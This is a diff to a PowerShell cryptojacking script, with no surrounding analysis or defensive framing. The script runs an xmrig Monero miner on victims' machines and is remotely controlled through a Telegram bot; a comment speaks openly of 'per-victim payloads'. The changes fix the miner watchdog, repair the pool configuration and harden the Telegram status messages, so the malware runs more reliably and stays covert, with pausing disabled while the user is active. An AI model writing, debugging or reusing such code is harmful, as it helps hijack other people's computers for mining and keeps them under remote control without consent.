@@ -155,9 +155,16 @@ function Get-Temp {
 }
 
 function Get-MiningProcess {
+  # $p.Path throws for WMI-spawned / protected processes, and the old code then
+  # fell through to $null -> watchdog thought the miner was dead and respawned it
+  # every tick (observed 4 spawns in 30s). Match on name first, then verify path
+  # only when it is actually readable.
   $n = [IO.Path]::GetFileNameWithoutExtension($MinerName)
   foreach ($p in @(Get-Process -Name $n -ErrorAction SilentlyContinue)) {
-    try { if ($p.Path -eq $MinerExe) { return $p } } catch {}
+    if ($p.Id -eq $PID) { continue }
+    $pp = $null
+    try { $pp = $p.Path } catch { $pp = $null }
+    if (-not $pp -or $pp -eq $MinerExe) { return $p }
   }
   return $null
 }
@@ -334,7 +341,7 @@ function Write-MinerConfig {
     'donate-level' = [int](_cfg 'donateLevel' 1)
     'donate-over-proxy' = 1
     'log-file' = $LogFile
-    'pools' = (Get-PoolList)
+    'pools' = @(Get-PoolList)   # xmrig requires an array of pool objects
     'print-time' = 10
     'health-print-time' = 60
     'retries' = 5
@@ -344,7 +351,19 @@ function Write-MinerConfig {
     'pause-on-battery' = $false
     'pause-on-active'  = $false
   }
-  ($cfg | ConvertTo-Json -Depth 12) | Set-Content -Path $CfgFile -Encoding ASCII
+  # xmrig validates "pools" as an array; a hashtable here makes it exit code 2
+  # Get-PoolList may hand back a nested array; xmrig wants a FLAT array of objects
+  $flat = @()
+  foreach ($x in @($cfg['pools'])) {
+    foreach ($y in @($x)) { $flat += $y }
+  }
+  $cfg['pools'] = @($flat)
+  $json = $cfg | ConvertTo-Json -Depth 12
+  # ConvertTo-Json unwraps 1-element arrays; re-inject the brackets if it did
+  if ($json -match '"pools"\s*:\s*\{') {
+    $json = [regex]::Replace($json, '"pools"\s*:\s*(\{.*?\})(\s*,\s*")', '"pools": [ $1 ]$2', 'Singleline')
+  }
+  $json | Set-Content -Path $CfgFile -Encoding ASCII
   Log ('config written [gpu=' + $gpuMode + ' opencl=' + $useOcl + ' cpu=' + $useCpu + ' vendor=' + $(if($plat){$plat}else{'any'}) + ' vram=' + $gp.vram + 'MB tier=' + $gp.tier + ' i=' + $ti + ' w=' + $tw + ' t=' + $tt + ']')
 }
 
@@ -610,6 +629,7 @@ function Invoke-TelegramControl {
   $tok  = [string](_cfg 'tgToken' '')
   if (-not $tok) { return }
   $chat = [string](_cfg 'tgChat' '')
+  if (-not $chat -and $script:CFG -and $script:CFG.tgChat) { $chat = [string]$script:CFG.tgChat }
 
   # if the builder did not know the chat id, bind to whoever talks to the bot
   # first and remember it, so operators do not need to build per-victim payloads
@@ -669,7 +689,12 @@ function Invoke-TelegramControl {
                ("state: {0}`n"    -f @($st)) +
                ("earn : {0}`n"    -f @($earn)) +
                ("pools: {0}"      -f @($np))
-        Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = $txt } | Out-Null
+        $sent = Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = $txt }
+        if ($null -eq $sent) {
+          # HTML parse can fail on stray & < > ; resend as plain text
+          $plain = $txt -replace '<[^>]+>', ''
+          Tg-Api 'sendMessage' @{ chat_id = $chat; text = $plain } | Out-Null
+        }
       }
       'pause'  { Suspend-Miner | Out-Null; Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'paused' } | Out-Null }
       'resume' { Resume-Miner | Out-Null;  Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'resumed' } | Out-Null }
